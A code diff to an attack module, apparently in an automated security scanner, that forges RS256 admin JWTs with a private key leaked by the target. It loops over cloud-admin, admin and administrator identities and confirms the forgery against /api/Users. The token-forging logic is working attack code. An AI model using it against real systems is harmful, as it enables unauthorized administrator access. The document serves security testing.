@@ -580,23 +580,34 @@ class CloudAdminJWT(AttackModule):
         from ..rs256 import sign_rs256
         import time as _t
         for source_url, der in self._candidate_keys(ctx, base):
-            claims = {
-                "status": "success",
-                "data": {"id": 1, "email": "admin@" + _host_of(base),
-                         "role": "admin"},
-                "iat": int(_t.time()),
-                "exp": int(_t.time()) + 3600,
-            }
-            try:
-                token = sign_rs256(der, claims)
-            except Exception:
-                continue
-            # Differential proof on an endpoint that rejects garbage:
-            # forged 200 + garbage 401/403 = the leaked key is live.
-            forged = ctx.client.get(
-                base + "/api/Users",
-                headers={"Authorization": f"Bearer {token}"})
-            if forged is None or forged.status_code != 200:
+            # Mint the privileged identities an IaC leak implies:
+            # cloud-admin first (the account IaC trees provision),
+            # then generic admin variants. First accepted wins.
+            forged = None
+            forged_email = None
+            for local in ("cloud-admin", "admin", "administrator"):
+                claims = {
+                    "status": "success",
+                    "data": {"id": 1,
+                             "email": f"{local}@" + _host_of(base),
+                             "role": "admin"},
+                    "iat": int(_t.time()),
+                    "exp": int(_t.time()) + 3600,
+                }
+                try:
+                    token = sign_rs256(der, claims)
+                except Exception:
+                    continue
+                # Differential proof: forged 200 + garbage rejected
+                # (below) = the leaked key is the live signing key.
+                resp = ctx.client.get(
+                    base + "/api/Users",
+                    headers={"Authorization": f"Bearer {token}"})
+                if resp is not None and resp.status_code == 200:
+                    forged = resp
+                    forged_email = claims["data"]["email"]
+                    break
+            if forged is None:
                 continue
             garbage = ctx.client.get(
                 base + "/api/Users",
@@ -604,14 +615,15 @@ class CloudAdminJWT(AttackModule):
             if garbage is not None and garbage.status_code == 200:
                 continue  # endpoint is public; proves nothing
             return [Finding(
-                title="RS256 JWT forged with a private key leaked by "
-                      "the target itself",
+                title="RS256 JWT forged with a leaked private key "
+                      "served by the target itself",
                 severity="critical",
                 category="auth",
                 endpoint=base + "/api/Users",
                 description=(
                     f"{source_url} serves a PEM RSA private key. A token "
-                    "signed with it (admin identity) was accepted by "
+                    "signed with it (" + str(forged_email) + " identity) "
+                    "was accepted by "
                     "/api/Users while a garbage token was rejected — "
                     "the leaked key is the app's live signing key, so "
                     "anyone can mint arbitrary identities."),
